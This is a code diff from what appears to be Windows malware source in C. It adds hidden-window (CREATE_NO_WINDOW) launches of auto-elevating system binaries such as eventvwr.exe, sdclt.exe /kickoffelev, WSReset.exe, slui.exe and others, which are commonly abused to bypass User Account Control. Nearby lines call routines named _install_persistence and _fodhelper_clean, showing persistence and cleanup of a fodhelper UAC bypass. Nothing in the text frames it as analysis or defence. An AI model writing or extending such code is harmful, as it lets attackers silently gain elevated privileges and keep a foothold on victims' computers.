@@ -850,8 +850,26 @@ void entry() {
             WCHAR c1[128]; lstrcpyW(c1, L"cmd.exe /c ComputerDefaults");
             if (CreateProcessW(0, c1, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s1, &p1)) { CloseHandle(p1.hThread); CloseHandle(p1.hProcess); } }
           { STARTUPINFOW s2; ZeroMemory(&s2, sizeof(s2)); s2.cb = sizeof(s2); PROCESS_INFORMATION p2;
-            WCHAR c2[16]; lstrcpyW(c2, L"sdclt.exe");
+            WCHAR c2[64]; lstrcpyW(c2, L"sdclt.exe /kickoffelev");
             if (CreateProcessW(0, c2, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s2, &p2)) { CloseHandle(p2.hThread); CloseHandle(p2.hProcess); } }
+          { STARTUPINFOW s3; ZeroMemory(&s3, sizeof(s3)); s3.cb = sizeof(s3); PROCESS_INFORMATION p3;
+            WCHAR c3[32]; lstrcpyW(c3, L"eventvwr.exe");
+            if (CreateProcessW(0, c3, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s3, &p3)) { CloseHandle(p3.hThread); CloseHandle(p3.hProcess); } }
+          { STARTUPINFOW s4; ZeroMemory(&s4, sizeof(s4)); s4.cb = sizeof(s4); PROCESS_INFORMATION p4;
+            WCHAR c4[32]; lstrcpyW(c4, L"mmc.exe");
+            if (CreateProcessW(0, c4, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s4, &p4)) { CloseHandle(p4.hThread); CloseHandle(p4.hProcess); } }
+          { STARTUPINFOW s5; ZeroMemory(&s5, sizeof(s5)); s5.cb = sizeof(s5); PROCESS_INFORMATION p5;
+            WCHAR c5[32]; lstrcpyW(c5, L"slui.exe");
+            if (CreateProcessW(0, c5, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s5, &p5)) { CloseHandle(p5.hThread); CloseHandle(p5.hProcess); } }
+          { STARTUPINFOW s6; ZeroMemory(&s6, sizeof(s6)); s6.cb = sizeof(s6); PROCESS_INFORMATION p6;
+            WCHAR c6[32]; lstrcpyW(c6, L"WSReset.exe");
+            if (CreateProcessW(0, c6, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s6, &p6)) { CloseHandle(p6.hThread); CloseHandle(p6.hProcess); } }
+          { STARTUPINFOW s7; ZeroMemory(&s7, sizeof(s7)); s7.cb = sizeof(s7); PROCESS_INFORMATION p7;
+            WCHAR c7[32]; lstrcpyW(c7, L"changepk.exe");
+            if (CreateProcessW(0, c7, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s7, &p7)) { CloseHandle(p7.hThread); CloseHandle(p7.hProcess); } }
+          { STARTUPINFOW s8; ZeroMemory(&s8, sizeof(s8)); s8.cb = sizeof(s8); PROCESS_INFORMATION p8;
+            WCHAR c8[32]; lstrcpyW(c8, L"verifier.exe");
+            if (CreateProcessW(0, c8, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s8, &p8)) { CloseHandle(p8.hThread); CloseHandle(p8.hProcess); } }
           ExitProcess(0);
       }
       if (!argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); _fodhelper_clean(); }
